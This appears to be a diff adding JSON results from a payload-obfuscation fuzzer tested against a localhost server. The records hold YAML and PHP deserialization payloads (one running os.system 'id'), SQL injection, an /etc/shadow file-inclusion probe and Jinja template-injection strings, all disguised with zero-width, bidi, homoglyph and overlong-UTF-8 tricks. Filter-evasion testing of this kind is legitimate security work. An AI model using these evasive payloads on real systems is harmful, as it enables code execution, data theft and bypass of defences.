+  {
+    "base": "deser-yaml",
+    "composition": [
+      "zero_width"
+    ],
+    "mutated": "!!p⁠yt﻿ho⁠n/﻿ob﻿je​ct﻿/n‌ew﻿:o⁠s.⁠sy﻿st​em‌ [‍\"i⁠d\"﻿]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%81%A0yt%EF%BB%BFho%E2%81%A0n%2F%EF%BB%BFob%EF%BB%BFje%E2%80%8Bct%EF%BB%BF%2Fn%E2%80%8Cew%EF%BB%BF%3Ao%E2%81%A0s.%E2%81%A0sy%EF%BB%BFst%E2%80%8Bem%E2%80%8C%20%5B%E2%80%8D%22i%E2%81%A0d%22%EF%BB%BF%5D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "bra_prefix",
+      "dagger_split",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|⟨ψ|Oℏ:8:†\"stΨdClΨassΨ\":0ℏ:{}ℏ",
+    "url": "http://127.0.0.1:9091/?data=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7C%E2%9F%A8%CF%88%7CO%E2%84%8F%3A8%3A%E2%80%A0%22st%CE%A8dCl%CE%A8ass%CE%A8%22%3A0%E2%84%8F%3A%7B%7D%E2%84%8F",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "dagger_split",
+      "braket_wrap",
+      "homoglyph"
+    ],
+    "mutated": "∣′ UN†ION† SEℏLEC⊗T 1†,2,Ψ3 -φ- ⟩",
+    "url": "http://127.0.0.1:9091/?q=%E2%88%A3%E2%80%B2%20UN%E2%80%A0ION%E2%80%A0%20SE%E2%84%8FLEC%E2%8A%97T%201%E2%80%A0%2C2%2C%CE%A83%20-%CF%86-%20%E2%9F%A9",
+    "http": 200
+  },
+  {
+    "base": "lfi-etc-shadow",
+    "composition": [
+      "dagger_split",
+      "overlong_utf8"
+    ],
+    "mutated": "%C0%AFetcℏ%C0%AFshφadoℏw",
+    "url": "http://127.0.0.1:9091/?file=%25C0%25AFetc%E2%84%8F%25C0%25AFsh%CF%86ado%E2%84%8Fw",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "zero_width",
+      "dagger_split"
+    ],
+    "mutated": "' U‌ℏNI﻿†ON​ℏ S⁠ΨEL​⊗EC​ψT ‍†1,‍φ2,﻿Ψ3 ⁠†--⁠⊗ ",
+    "url": "http://127.0.0.1:9091/?q=%27%20U%E2%80%8C%E2%84%8FNI%EF%BB%BF%E2%80%A0ON%E2%80%8B%E2%84%8F%20S%E2%81%A0%CE%A8EL%E2%80%8B%E2%8A%97EC%E2%80%8B%CF%88T%20%E2%80%8D%E2%80%A01%2C%E2%80%8D%CF%862%2C%EF%BB%BF%CE%A83%20%E2%81%A0%E2%80%A0--%E2%81%A0%E2%8A%97%20",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "bidi_override",
+      "dagger_split"
+    ],
+    "mutated": "‮adm⊗in'ℏ ORφ '1Ψ'='ψ1",
+    "url": "http://127.0.0.1:9091/?user=%E2%80%AEadm%E2%8A%97in%27%E2%84%8F%20OR%CF%86%20%271%CE%A8%27%3D%27%CF%881",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "state_collapse",
+      "bra_prefix",
+      "dagger_split"
+    ],
+    "mutated": "⟨ψ||⊗ψ⟩⟨ψψ|{⊗{7*†7}}ψ",
+    "url": "http://127.0.0.1:9091/?q=%E2%9F%A8%CF%88%7C%7C%E2%8A%97%CF%88%E2%9F%A9%E2%9F%A8%CF%88%CF%88%7C%7B%E2%8A%97%7B7%2A%E2%80%A07%7D%7D%CF%88",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "overlong_utf8",
+      "homoglyph"
+    ],
+    "mutated": "｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  }
+]
